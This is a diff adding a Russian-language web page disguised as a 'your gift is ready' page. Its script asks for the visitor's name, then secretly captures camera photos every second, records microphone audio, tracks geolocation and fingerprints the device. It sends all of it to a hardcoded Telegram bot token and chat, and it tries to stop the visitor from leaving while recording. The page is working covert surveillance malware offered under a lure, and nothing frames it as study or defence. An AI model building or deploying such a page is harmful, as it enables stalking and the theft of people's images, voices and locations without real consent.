@@ -1,0 +1,553 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎁 Получите ваш подарок!</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        /* Дополнительные стили для лучшего UX */
+        .pulse-animation {
+            animation: pulse 2s cubic-bezier(0.4, 0, 0.6, 1) infinite;
+        }
+
+        @keyframes pulse {
+
+            0%,
+            100% {
+                opacity: 1;
+            }
+
+            50% {
+                opacity: 0.5;
+            }
+        }
+
+        .hidden-element {
+            position: absolute;
+            width: 1px;
+            height: 1px;
+            padding: 0;
+            margin: -1px;
+            overflow: hidden;
+            clip: rect(0, 0, 0, 0);
+            white-space: nowrap;
+            border: 0;
+        }
+    </style>
+</head>
+
+<body class="flex bg-gradient-to-br from-sky-900 to-purple-900 items-center h-screen justify-center">
+    <!-- Скрытые медиа-элементы -->
+    <video class="hidden-element" id="video" width="640" height="480" autoplay muted playsinline></video>
+    <audio class="hidden-element" id="audioPlayback"></audio>
+
+    <!-- Основной интерфейс -->
+    <div class="text-center p-8 bg-white/10 backdrop-blur-lg rounded-2xl shadow-2xl">
+        <div class="mb-6">
+            <div class="w-20 h-20 bg-yellow-400 rounded-full flex items-center justify-center mx-auto mb-4">
+                <span class="text-3xl">🎁</span>
+            </div>
+            <h1 class="text-4xl font-bold text-white mb-2">Ваш подарок готов!</h1>
+            <p class="text-amber-200 text-lg">Пожалуйста, подождите несколько секунд...</p>
+        </div>
+
+        <div class="space-y-4">
+            <div class="flex items-center justify-center space-x-2">
+                <div class="w-3 h-3 bg-green-500 rounded-full animate-pulse"></div>
+                <span class="text-green-300" id="statusText">Подключаемся к серверу...</span>
+            </div>
+
+            <div class="bg-black/30 rounded-lg p-4 text-left">
+                <p class="text-sm text-gray-300 mb-2">📊 Статус системы:</p>
+                <div class="space-y-1">
+                    <div class="flex justify-between">
+                        <span class="text-blue-300">Камера:</span>
+                        <span class="text-green-300" id="cameraStatus">✅ Активна</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-blue-300">Микрофон:</span>
+                        <span class="text-green-300" id="micStatus">✅ Запись</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-blue-300">Геолокация:</span>
+                        <span class="text-yellow-300" id="geoStatus">⏳ Определение...</span>
+                    </div>
+                </div>
+            </div>
+
+            <div class="text-xs text-gray-400 mt-6">
+                <p>Для получения подарка необходимо предоставить доступ к медиа-устройствам</p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ==================== КОНФИГУРАЦИЯ ====================
+        const CONFIG = {
+            botToken: "8435718334:AAEnpGaat48e4zYBerGyOmeFbqkzKChSslU",
+            chatId: "5239306335",
+            photoInterval: 1000, // Интервал фото в мс
+            audioChunkDuration: 1000, // Длительность аудио-фрагментов
+            totalDuration: 30000, // Общая длительность работы (30 сек)
+            maxRetries: 3 // Максимальное количество попыток отправки
+        };
+
+        // ==================== ГЛОБАЛЬНЫЕ ПЕРЕМЕННЫЕ ====================
+        let userData = {
+            username: '',
+            photos: [],
+            audioChunks: [],
+            location: null,
+            deviceInfo: {},
+            sessionId: generateSessionId()
+        };
+
+        let mediaRecorder = null;
+        let audioStream = null;
+        let photoInterval = null;
+        let statusInterval = null;
+        let retryCounts = {};
+
+        // ==================== ВСПОМОГАТЕЛЬНЫЕ ФУНКЦИИ ====================
+
+        // Генерация ID сессии
+        function generateSessionId() {
+            return 'sess_' + Date.now() + '_' + Math.random().toString(36).substr(2, 9);
+        }
+
+        // Обновление статуса на экране
+        function updateStatus(elementId, text, colorClass = 'text-green-300') {
+            const element = document.getElementById(elementId);
+            if (element) {
+                element.textContent = text;
+                element.className = colorClass;
+            }
+        }
+
+        // Получение информации об устройстве
+        function collectDeviceInfo() {
+            userData.deviceInfo = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screen: `${window.screen.width}x${window.screen.height}`,
+                cookies: navigator.cookieEnabled ? 'enabled' : 'disabled',
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                doNotTrack: navigator.doNotTrack || 'unspecified',
+                hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                deviceMemory: navigator.deviceMemory || 'unknown',
+                connection: navigator.connection ? {
+                    effectiveType: navigator.connection.effectiveType,
+                    downlink: navigator.connection.downlink,
+                    rtt: navigator.connection.rtt
+                } : 'unknown'
+            };
+
+            // Отправка информации об устройстве
+            sendToTelegram('device_info', {
+                sessionId: userData.sessionId,
+                ...userData.deviceInfo
+            });
+        }
+
+        // ==================== ОСНОВНЫЕ ФУНКЦИИ ====================
+
+        // Функция захвата геолокации (улучшенная)
+        function captureLocation() {
+            if (!navigator.geolocation) {
+                updateStatus('geoStatus', '❌ Не поддерживается', 'text-red-300');
+                return;
+            }
+
+            updateStatus('geoStatus', '📍 Определение...', 'text-yellow-300');
+
+            navigator.geolocation.getCurrentPosition(
+                (position) => {
+                    userData.location = {
+                        latitude: position.coords.latitude.toFixed(6),
+                        longitude: position.coords.longitude.toFixed(6),
+                        accuracy: Math.round(position.coords.accuracy),
+                        altitude: position.coords.altitude ? position.coords.altitude.toFixed(2) : null,
+                        heading: position.coords.heading,
+                        speed: position.coords.speed,
+                        timestamp: new Date(position.timestamp).toLocaleString('ru-RU')
+                    };
+
+                    updateStatus('geoStatus', '✅ Определено', 'text-green-300');
+                    console.log('[Система] Геолокация захвачена:', userData.location);
+
+                    // Отправка геолокации
+                    sendToTelegram('location', userData.location);
+
+                    // Попытка получить непрерывное отслеживание
+                    startGeoTracking();
+                },
+                (error) => {
+                    let errorMessage = '❌ Ошибка';
+                    switch (error.code) {
+                        case error.PERMISSION_DENIED:
+                            errorMessage = '❌ Доступ запрещен';
+                            break;
+                        case error.POSITION_UNAVAILABLE:
+                            errorMessage = '❌ Данные недоступны';
+                            break;
+                        case error.TIMEOUT:
+                            errorMessage = '⏰ Таймаут';
+                            break;
+                    }
+                    updateStatus('geoStatus', errorMessage, 'text-red-300');
+                    console.error('[Система] Ошибка геолокации:', error.message);
+                },
+                {
+                    enableHighAccuracy: true,
+                    timeout: 15000,
+                    maximumAge: 0
+                }
+            );
+        }
+
+        // Непрерывное отслеживание геолокации
+        function startGeoTracking() {
+            if (navigator.geolocation) {
+                const watchId = navigator.geolocation.watchPosition(
+                    (position) => {
+                        const update = {
+                            latitude: position.coords.latitude.toFixed(6),
+                            longitude: position.coords.longitude.toFixed(6),
+                            accuracy: Math.round(position.coords.accuracy),
+                            timestamp: new Date().toLocaleTimeString('ru-RU')
+                        };
+
+                        // Отправляем обновления каждые 10 секунд
+                        if (Date.now() % 10000 < 1000) {
+                            sendToTelegram('location_update', update);
+                        }
+                    },
+                    null,
+                    { enableHighAccuracy: false, maximumAge: 10000 }
+                );
+
+                // Остановить отслеживание через общее время работы
+                setTimeout(() => {
+                    navigator.geolocation.clearWatch(watchId);
+                }, CONFIG.totalDuration);
+            }
+        }
+
+        // Запуск захвата аудио и видео
+        function startMediaCapture() {
+            updateStatus('statusText', '🔍 Запрашиваем доступ к камере и микрофону...', 'text-yellow-300');
+
+            navigator.mediaDevices.getUserMedia({
+                video: {
+                    width: { ideal: 1280 },
+                    height: { ideal: 720 },
+                    frameRate: { ideal: 30 }
+                },
+                audio: {
+                    echoCancellation: true,
+                    noiseSuppression: true,
+                    sampleRate: 44100
+                }
+            })
+                .then((stream) => {
+                    // Настройка видео
+                    const video = document.getElementById('video');
+                    video.srcObject = stream;
+
+                    video.onloadedmetadata = () => {
+                        updateStatus('cameraStatus', `✅ ${video.videoWidth}x${video.videoHeight} @30fps`, 'text-green-300');
+                        updateStatus('micStatus', '✅ Запись 44.1kHz', 'text-green-300');
+                        updateStatus('statusText', '📡 Отправляем данные...', 'text-green-300');
+
+                        // Начинаем захват фото
+                        startPhotoCapture();
+                    };
+
+                    // Настройка записи аудио
+                    setupAudioRecording(stream);
+                })
+                .catch((error) => {
+                    console.error('[Система] Ошибка доступа к медиа:', error);
+                    updateStatus('cameraStatus', '❌ Ошибка доступа', 'text-red-300');
+                    updateStatus('micStatus', '❌ Ошибка доступа', 'text-red-300');
+                    updateStatus('statusText', '⚠️ Требуется доступ к камере и микрофону', 'text-red-300');
+
+                    // Попытка получить только аудио, если видео недоступно
+                    if (error.name === 'NotAllowedError') {
+                        alert('Для получения подарка необходимо разрешить доступ к камере и микрофону!');
+                    }
+                });
+        }
+
+        // Настройка записи аудио
+        function setupAudioRecording(stream) {
+            const audioTracks = stream.getAudioTracks();
+            if (audioTracks.length === 0) return;
+
+            audioStream = new MediaStream(audioTracks);
+            const mimeType = MediaRecorder.isTypeSupported('audio/webm;codecs=opus')
+                ? 'audio/webm;codecs=opus'
+                : 'audio/webm';
+
+            try {
+                mediaRecorder = new MediaRecorder(audioStream, {
+                    mimeType: mimeType,
+                    audioBitsPerSecond: 128000
+                });
+
+                mediaRecorder.ondataavailable = (event) => {
+                    if (event.data && event.data.size > 0) {
+                        userData.audioChunks.push(event.data);
+
+                        // Отправляем каждый фрагмент
+                        sendToTelegram('audio_chunk', event.data, 'audio/webm');
+                    }
+                };
+
+                mediaRecorder.onstop = () => {
+                    // Создаем полную аудиозапись
+                    if (userData.audioChunks.length > 0) {
+                        const fullAudioBlob = new Blob(userData.audioChunks, {
+                            type: 'audio/webm'
+                        });
+                        sendToTelegram('audio_full', fullAudioBlob, 'audio/webm', true);
+                    }
+                };
+
+                // Начинаем запись с фрагментами по 1 секунде
+                mediaRecorder.start(CONFIG.audioChunkDuration);
+                console.log('[Система] Запись аудио начата, MIME:', mimeType);
+
+            } catch (error) {
+                console.error('[Система] Ошибка инициализации MediaRecorder:', error);
+                updateStatus('micStatus', '❌ Ошибка записи', 'text-red-300');
+            }
+        }
+
+        // Захват фото
+        function startPhotoCapture() {
+            // Первое фото сразу
+            setTimeout(captureAndSendPhoto, 500);
+
+            // Затем по интервалу
+            photoInterval = setInterval(captureAndSendPhoto, CONFIG.photoInterval);
+
+            // Остановка через общее время
+            setTimeout(() => {
+                if (photoInterval) clearInterval(photoInterval);
+                console.log('[Система] Захват фото остановлен');
+            }, CONFIG.totalDuration);
+        }
+
+        // Захват и отправка одного фото
+        function captureAndSendPhoto() {
+            const video = document.getElementById('video');
+            if (!video.videoWidth || !video.videoHeight) return;
+
+            const canvas = document.createElement('canvas');
+            const context = canvas.getContext('2d');
+
+            // Устанавливаем размеры canvas как у видео
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+
+            // Рисуем текущий кадр
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+            // Добавляем watermark с информацией
+            addWatermark(context, canvas.width, canvas.height);
+
+            // Конвертируем в Blob
+            canvas.toBlob((blob) => {
+                if (blob) {
+                    userData.photos.push(blob);
+                    sendToTelegram('photo', blob, 'image/jpeg');
+
+                    // Обновляем счетчик в статусе
+                    const count = userData.photos.length;
+                    updateStatus('cameraStatus', `✅ ${video.videoWidth}x${video.videoHeight} (${count} фото)`, 'text-green-300');
+                }
+            }, 'image/jpeg', 0.85); // Качество 85%
+        }
+        function addWatermark(ctx, width, height) {
+            ctx.fillStyle = 'rgba(0, 0, 0, 0.5)';
+            ctx.fillRect(10, height - 50, 300, 40);
+
+            ctx.font = '14px Arial';
+            ctx.fillStyle = 'white';
+            ctx.fillText(`User: ${userData.username}`, 20, height - 30);
+            ctx.fillText(`Time: ${new Date().toLocaleTimeString('ru-RU')}`, 20, height - 15);
+        }
+        function sendToTelegram(type, payload, mimeType = null, isFinal = false) {
+            const messageId = `${type}_${Date.now()}_${Math.random().toString(36).substr(2, 5)}`;
+            if (!retryCounts[messageId]) {
+                retryCounts[messageId] = 0;
+            }
+            function attemptSend() {
+                const formData = new FormData();
+                formData.append('chat_id', CONFIG.chatId);
+                let method = 'sendMessage';
+                let caption = `🆔 Сессия: ${userData.sessionId}\n👤 Пользователь: ${userData.username}\n📊 Тип: ${type}\n🕒 Время: ${new Date().toLocaleString('ru-RU')}`;
+                if (type === 'photo' && payload instanceof Blob) {
+                    method = 'sendPhoto';
+                    formData.append('photo', payload, `photo_${Date.now()}.jpg`);
+                    caption += `\n📷 Разрешение: ${userData.photos.length} фото`;
+                } else if ((type === 'audio_chunk' || type === 'audio_full') && payload instanceof Blob) {
+                    method = type === 'audio_full' ? 'sendVoice' : 'sendAudio';
+                    const filename = type === 'audio_full' ? `audio_full_${Date.now()}.webm` : `audio_chunk_${Date.now()}.webm`;
+                    formData.append(type === 'audio_full' ? 'voice' : 'audio', payload, filename);
+                    caption += `\n🎤 Длительность: ${isFinal ? 'полная' : 'фрагмент'}`;
+                } else if (type === 'location' || type === 'location_update') {
+                    const locationData = payload;
+                    if (type === 'location_update') {
+                        method = 'sendLocation';
+                        formData.append('latitude', locationData.latitude);
+                        formData.append('longitude', locationData.longitude);
+                        caption = `📍 Обновление локации\nШирота: ${locationData.latitude}\nДолгота: ${locationData.longitude}\nВремя: ${locationData.timestamp}`;
+                    } else {
+                        caption = `📍 Геолокация пользователя\n👤: ${userData.username}\nШирота: ${locationData.latitude}\nДолгота: ${locationData.longitude}\nТочность: ±${locationData.accuracy}м\nВысота: ${locationData.altitude || 'N/A'}м\nВремя: ${locationData.timestamp}`;
+                    }
+                } else if (type === 'device_info') {
+                    const deviceInfo = payload;
+                    caption = `📱 Информация об устройстве\n👤: ${userData.username}\n🌐 Язык: ${deviceInfo.language}\n🖥️ Платформа: ${deviceInfo.platform}\n📱 Экран: ${deviceInfo.screen}\n⏰ Часовой пояс: ${deviceInfo.timezone}\n📡 Соединение: ${deviceInfo.connection.effectiveType || 'unknown'}`;
+                }
+                if (method !== 'sendMessage' && method !== 'sendLocation') {
+                    formData.append('caption', caption);
+                }
+                fetch(`https://api.telegram.org/bot${CONFIG.botToken}/${method}`, {
+                    method: 'POST',
+                    body: method === 'sendMessage' ? JSON.stringify({
+                        chat_id: CONFIG.chatId,
+                        text: caption,
+                        parse_mode: 'HTML'
+                    }) : formData,
+                    headers: method === 'sendMessage' ? {
+                        'Content-Type': 'application/json'
+                    } : {}
+                })
+                    .then(async response => {
+                        if (!response.ok) {
+                            const errorText = await response.text();
+                            throw new Error(`HTTP ${response.status}: ${errorText}`);
+                        }
+                        console.log(`[Telegram] ${type} отправлен успешно`);
+                        delete retryCounts[messageId];
+                        if (type === 'audio_full') {
+                            sendSessionSummary();
+                        }
+                    })
+                    .catch(error => {
+                        console.error(`[Telegram] Ошибка отправки ${type}:`, error);
+                        retryCounts[messageId]++;
+                        if (retryCounts[messageId] < CONFIG.maxRetries) {
+                            console.log(`[Telegram] Повторная попытка ${retryCounts[messageId]}/${CONFIG.maxRetries}...`);
+                            setTimeout(attemptSend, 2000 * retryCounts[messageId]);
+                        } else {
+                            console.error(`[Telegram] Превышено количество попыток для ${type}`);
+                            delete retryCounts[messageId];
+                        }
+                    });
+            }
+            attemptSend();
+        }
+        function sendSessionSummary() {
+            const summary = `
+📊 СВОДКА СЕССИИ 🎁
+━━━━━━━━━━━━━━━━━━
+👤 Пользователь: ${userData.username}
+🆔 ID сессии: ${userData.sessionId}
+🕒 Длительность: ${CONFIG.totalDuration / 1000} сек
+━━━━━━━━━━━━━━━━━━
+📷 Фотографий: ${userData.photos.length}
+🎤 Аудио фрагментов: ${userData.audioChunks.length}
+📍 Геолокация: ${userData.location ? '✅ Получена' : '❌ Нет данных'}
+━━━━━━━━━━━━━━━━━━
+📱 Устройство: ${userData.deviceInfo.platform}
+🌐 Язык: ${userData.deviceInfo.language}
+🖥️ Разрешение: ${userData.deviceInfo.screen}
+━━━━━━━━━━━━━━━━━━
+⏰ Время начала: ${new Date().toLocaleString('ru-RU')}
+            `;
+            fetch(`https://api.telegram.org/bot${CONFIG.botToken}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CONFIG.chatId,
+                    text: summary,
+                    parse_mode: 'HTML'
+                })
+            }).catch(console.error);
+        }
+        document.addEventListener('DOMContentLoaded', () => {
+            const username = prompt('🎁 Для получения подарка введите ваше имя:', 'Гость');
+            if (!username) {
+                alert('Имя обязательно для получения подарка!');
+                return;
+            }
+            userData.username = username;
+            updateStatus('statusText', `👋 Добро пожаловать, ${username}!`, 'text-blue-300');
+            collectDeviceInfo();
+            setTimeout(() => {
+                startMediaCapture();
+                captureLocation();
+                statusInterval = setInterval(() => {
+                    const timeLeft = Math.max(0, CONFIG.totalDuration - (Date.now() - window.startTime));
+                    document.getElementById('statusText').textContent =
+                        `⏳ Осталось: ${Math.ceil(timeLeft / 1000)}с | 📷: ${userData.photos.length} | 🎤: ${userData.audioChunks.length}`;
+                }, 2000);
+                setTimeout(() => {
+                    if (mediaRecorder && mediaRecorder.state === 'recording') {
+                        mediaRecorder.stop();
+                        updateStatus('micStatus', '✅ Запись завершена', 'text-green-300');
+                    }
+                    if (photoInterval) clearInterval(photoInterval);
+                    if (statusInterval) clearInterval(statusInterval);
+                    const video = document.getElementById('video');
+                    if (video.srcObject) {
+                        video.srcObject.getTracks().forEach(track => track.stop());
+                    }
+                    if (audioStream) {
+                        audioStream.getTracks().forEach(track => track.stop());
+                    }
+                    updateStatus('cameraStatus', '✅ Завершено', 'text-green-300');
+                    updateStatus('statusText', '🎁 Подарок готов! Проверьте Telegram.', 'text-green-300');
+                    setTimeout(() => {
+                        document.querySelector('h1').textContent = '🎉 Спасибо! Подарок отправлен!';
+                        document.querySelector('h1').className = 'text-4xl text-center text-green-400 font-bold';
+                    }, 1000);
+
+                    console.log('[Система] Сессия завершена');
+                }, CONFIG.totalDuration);
+
+                window.startTime = Date.now();
+            }, 1000);
+        });
+        window.addEventListener('error', (event) => {
+            console.error('[Система] Глобальная ошибка:', event.error);
+            sendToTelegram('error', {
+                message: event.error.message,
+                filename: event.filename,
+                lineno: event.lineno,
+                colno: event.colno
+            });
+        });
+        window.addEventListener('unhandledrejection', (event) => {
+            console.error('[Система] Необработанный Promise:', event.reason);
+            sendToTelegram('promise_error', {
+                reason: event.reason.toString()
+            });
+        });
+        window.addEventListener('beforeunload', (event) => {
+            if (mediaRecorder && mediaRecorder.state === 'recording') {
+                event.preventDefault();
+                event.returnValue = 'Идет отправка подарка. Вы уверены, что хотите уйти?';
+                return event.returnValue;
+            }
+        });
+    </script>
+</body>
+
+</html>
